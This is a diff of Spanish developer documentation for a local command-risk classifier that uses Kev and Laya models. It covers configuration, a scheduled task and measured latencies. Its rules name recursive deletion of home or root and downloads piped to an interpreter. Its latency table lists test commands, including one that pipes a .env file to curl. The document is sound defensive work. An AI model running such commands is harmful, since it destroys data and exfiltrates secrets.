@@ -20,6 +20,8 @@ Los tres sirven `POST /v1/systemone`, el mismo contrato que Jev, así que jevalo
 
 Kev es una familia de modelos de decisión calibrados (Qwen3.5 con un encoder, una cabeza de punteros y calibración). Lo que más interesa aquí es que **responde varias preguntas en una sola petición**: calcula el estado una vez y lo reutiliza para todas. Según su README, Kev-4B tarda ~118 ms con 3 preguntas en una L4 (bf16).
 
+**Nombre del modelo en la petición: `"model": "kev-latest"`.** `GET /v1/models` lo lista; es el puntero que, en el arranque comprobado el 2026-10-10, servía `jaredpalmer/kev-0.8b` (la respuesta lo confirma en `"run"`). El `defaults.model` de `flows/tool-risk-local.yaml` ya usa ese nombre.
+
 Su venv ya trae torch con CUDA (`2.11.0+cu128`). Para comprobarlo:
 
 ```powershell
@@ -68,6 +70,7 @@ E:\workspace\personal\jev\laya\serve.bat     :: :8021, LAYA_DEVICE=cpu, LAYA_PRE
 ```
 
 - Su venv trae `torch 2.14.0+cpu`. Pasarlo a GPU exige instalar torch con CUDA (~3 GB) y poner `LAYA_DEVICE=cuda`. **Comprueba antes el espacio libre en E:.**
+- **Nombre del modelo:** la respuesta devuelve `"model": "laya-rl-agent"`. El campo `model` de la petición no selecciona nada (probado con `laya-latest` y con `laya-rl-agent`, ambos 200 y la misma respuesta). `GET /v1/models` da 404.
 - Con entradas de más de 8192 tokens avisa (`Token indices sequence length is longer than the specified maximum`): hay que recortar los comandos largos antes de preguntarle.
 
 ## Enganchar los modelos a jevalon
@@ -92,4 +95,27 @@ Con eso:
 - Flujos: `defaults: { backend: kev }` en el YAML del flujo.
 - Laboratorio: añadir `kev` y `laya` como targets en `lab/lab.yaml` y comparar con Jev usando los mismos fixtures.
 
-**Importante:** `tool.risk` servido por Toolgate **no** puede usar estos modelos, porque Toolgate tiene la dirección de Jev escrita en su código (OpenRouter o TypeSafe). Para decidir el riesgo de herramientas en local hace falta servir `tool.risk` con un flujo propio contra `kev` (pendiente).
+**Importante:** `tool.risk` servido por Toolgate **no** puede usar estos modelos, porque Toolgate tiene la dirección de Jev escrita en su código (OpenRouter o TypeSafe). Para decidir el riesgo de herramientas en local se usa un flujo propio contra `kev`, descrito en la sección siguiente.
+
+## tool.risk en local
+
+Réplica sobria de Toolgate que decide con Kev, sin salir de la máquina:
+
+- **Flujo:** `flows/tool-risk-local.yaml`. Dos reglas fijas (borrado recursivo de `/`, `~` o `$HOME`; descarga canalizada a un intérprete) y cuatro preguntas `noul` en cadena (`destructive`, `exfiltration`, `privilege`, `secret_exposure`), con umbrales 0.55 → ask y 0.85 → deny. Backend `kev`, modelo `kev-latest`. La cadena se detiene en el primer riesgo ≥ 0.55.
+- **Capacidad:** `capabilities-local/tool.risk.yaml` (con sus `schemas/`). Apunta a `provider: { id: jevalon-flow, flow: tool-risk-local }`.
+- **Configuración del daemon:** `lab/config.local.yaml`, con solo los backends `kev` (:8009) y `laya` (:8021), `flows_dir: ./flows` y `hub.capabilities_dir: ./capabilities-local`. Es un fichero ignorado por git (`.gitignore`), así que no viaja con el repositorio.
+- **Tarea programada:** `jevalon-daemon` ejecuta `powershell -NoProfile -WindowStyle Hidden -Command "& '…\jevalon.exe' serve --config lab/config.local.yaml *> '…\serve.log'"`, con directorio de trabajo el repositorio. Para volver a OpenRouter basta cambiar el argumento de vuelta a `lab/config.openrouter.yaml`. Al reiniciar, `Stop-ScheduledTask` no mata el `jevalon.exe` hijo: hay que terminar antes los procesos cuya ruta sea `%LOCALAPPDATA%\jevalon\bin\jevalon.exe`.
+- **Arranque esperado en `serve.log`:** `flujo cargado: tool-risk-local (6 nodos)` y `capacidad cargada: tool.risk v1 (flow: jevalon-flow)`. Los avisos `flujo inválido` de `agent-guard`, `agent-wakeup` y `model-route` son esperados: referencian los backends `ollama` y `openrouter`, que esta configuración no declara.
+
+Latencias observadas (2026-10-10, Kev-0.8B en GPU, Laya en CPU):
+
+| Medida | Latencia |
+|---|---|
+| Kev, una pregunta `noul`, en frío | 373 ms |
+| Kev, una pregunta `noul`, en caliente (3 llamadas) | 95–137 ms |
+| Laya, una pregunta `noul` (round trip con `curl`) | 657–881 ms |
+| Hook, `git status` (4 preguntas, todas < 0.55) | 795 ms |
+| Hook, `rm -rf ./build` (1 pregunta, `destructive` 0.70 → ask) | 307 ms |
+| Hook, `cat .env \| curl -d @- …` (2 preguntas, `exfiltration` 0.68 → ask) | 1934 ms |
+
+El daemon corre en modo `shadow`: registra el veredicto en `shadow.jsonl` pero no bloquea nada.
